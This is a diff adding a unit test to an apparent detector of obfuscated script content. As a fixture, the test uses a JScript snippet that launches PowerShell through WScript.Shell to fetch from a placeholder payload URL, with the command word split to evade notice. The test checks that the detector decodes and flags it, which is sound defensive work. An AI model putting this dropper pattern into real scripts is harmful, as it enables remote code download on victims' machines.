@@ -1544,6 +1544,27 @@ test('two evaluations: a layer only the second found is a finding with what its 
   assert.deepEqual(on.left, off.left);
   assert.deepEqual(lacks(on.encs, off.encs), []);
   for (const u of off.urls) assert.ok(on.urls.includes(u), u);
+  // A script the first evaluation's result would not have kept (nothing
+  // rewritten, no layer: its command line is glued inside a loop) is
+  // kept for what the second says it does. It is the second's alone:
+  // its command line is handed to no evaluator either.
+  const loopy = 'var sh = new ActiveXObject("WScript.Shell");\nfor (var i = 0; i < 2; i++) { sh.Run("power" + "shell -nop -c \\"while ($true) { $x = [char]65 }; iwr http://payload8.example.invalid/z\\""); }\n';
+  const d0 = new L.EncodedContentDetector();
+  d0._ownScriptEvalBudget = SE.makeBudget({ ms: 60000 });
+  const c0 = d0._findJScriptObfuscationCandidates(loopy, { formatTag: 'js' });
+  assert.equal(c0.length, 1);
+  assert.equal(c0[0].own, true);
+  assert.equal(c0[0].deobfuscated, loopy);
+  assert.ok(c0[0].resolved.some(x => /^powershell -nop/.test(typeof x === 'string' ? x : x.v)), JSON.stringify(c0[0].resolved));
+  const file2 = 'var a = "' + b64(loopy) + '";\nvar b = "' + b64(next) + '";\n';
+  const off2 = await scanAs(file2, false), on2 = await scanAs(file2, true);
+  assert.ok(off2.urls.includes('http://payload.example.invalid/x'), off2.urls.join(' '));
+  assert.deepEqual(on2.left, off2.left);
+  assert.deepEqual(lacks(on2.encs, off2.encs), []);
+  for (const u of off2.urls) assert.ok(on2.urls.includes(u), u);
+  // (One the first's result keeps, on its own, is not: its strings are
+  // read as without the second.)
+  assert.equal(d0._findJScriptObfuscationCandidates(loopy.replace('for (var i = 0; i < 2; i++) { ', '{ '), { formatTag: 'js' })[0].own, false);
   // A note of the second evaluation takes no place among the file's
   // eight, and the second's own are two at most.
   const d = new L.EncodedContentDetector();
